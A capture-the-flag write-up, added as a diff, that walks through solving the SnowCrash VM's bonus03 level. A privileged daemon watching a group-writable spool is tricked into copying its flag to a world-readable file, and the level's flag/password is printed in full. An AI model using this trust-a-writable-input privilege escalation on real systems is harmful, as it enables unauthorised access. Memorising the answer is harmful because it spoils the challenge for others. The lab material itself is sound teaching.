@@ -1,0 +1,71 @@
+bonus03 — session transcript (real terminal output from the SnowCrash VM)
+=========================================================================
+
+$ ssh -p 4242 bonus03@127.0.0.1
+bonus03@snowcrash:~$ cat README
+CIC watches everything. Even the things you think you hid.
+
+bonus03@snowcrash:~$ id
+uid=3003(bonus03) gid=3003(bonus03) groups=3003(bonus03),1001(levelgroup),4010(cic_grp)
+
+----------------------------------------------------------------------
+Recon: a daemon as flagbonus03 watching a group-writable spool
+----------------------------------------------------------------------
+
+bonus03@snowcrash:~$ systemctl cat cic.service
+[Service]
+Type=forking
+User=flagbonus03
+Group=flagbonus03
+ExecStart=/opt/snowcrash/bonus03/cic
+Restart=always
+
+bonus03@snowcrash:~$ ps -u flagbonus03 -o pid,cmd
+    658 /opt/snowcrash/bonus03/cic
+
+bonus03@snowcrash:~$ ls -la /opt/snowcrash/bonus03/
+-rwxr-x--- 1 flagbonus03 flagbonus03 17056 Jun  9  2026 cic   # unreadable
+
+bonus03@snowcrash:~$ stat -c '%A %U:%G %n' /var/spool/cic
+drwxrwsr-x flagbonus03:cic_grp /var/spool/cic                 # we're in cic_grp
+bonus03@snowcrash:~$ touch /var/spool/cic/.wtest && echo WRITABLE && rm /var/spool/cic/.wtest
+WRITABLE
+
+----------------------------------------------------------------------
+Binary (carved from VDI, disassembled) — the classification logic
+----------------------------------------------------------------------
+
+host$ objdump -T cic | awk '/UND/{print $NF}' | sort -u
+... inotify_init1 inotify_add_watch fopen fread strstr strcmp snprintf open write mkdir setsid ...
+
+# .rodata (ordered): /var/spool/cic ; delivery.json ; %s/%s ;
+#   "action":"report" ; "action": "report" ; /home/flagbonus03/.flag ;
+#   /tmp/cic_report ; %s\n ; "payload classification tier: %d" ; ...
+#
+# Behaviour: inotify-watch the spool; on file "delivery.json",
+#   if strstr(payload,'"action":"report"') -> open /home/flagbonus03/.flag,
+#   write it ("%s\n") to /tmp/cic_report (created world-readable).
+
+----------------------------------------------------------------------
+Exploit + proof
+----------------------------------------------------------------------
+
+bonus03@snowcrash:~$ printf '{"action":"report"}\n' > /var/spool/cic/delivery.json
+bonus03@snowcrash:~$ sleep 1; ls -la /tmp/cic_report; cat /tmp/cic_report
+-rw-r--r-- 1 flagbonus03 flagbonus03 26 Dec 10 10:43 /tmp/cic_report
+mof3b3iud5c3p35bsv9aua0bj
+# report owned by flagbonus03 -> the daemon read its own asset store for us
+
+bonus03@snowcrash:~$ rm -f /var/spool/cic/delivery.json /tmp/cic_report   # cleanup
+
+----------------------------------------------------------------------
+Verify: the flag is the bonus04 password
+----------------------------------------------------------------------
+
+$ ssh -p 4242 bonus04@127.0.0.1          # password: mof3b3iud5c3p35bsv9aua0bj
+bonus04@snowcrash:~$ id
+uid=3004(bonus04) gid=3004(bonus04) groups=3004(bonus04),1001(levelgroup),4011(juanita_grp)
+bonus04@snowcrash:~$ cat README
+Juanita understood things others didn't bother to read.
+
+bonus03 SOLVED. Flag (bonus04 password): mof3b3iud5c3p35bsv9aua0bj
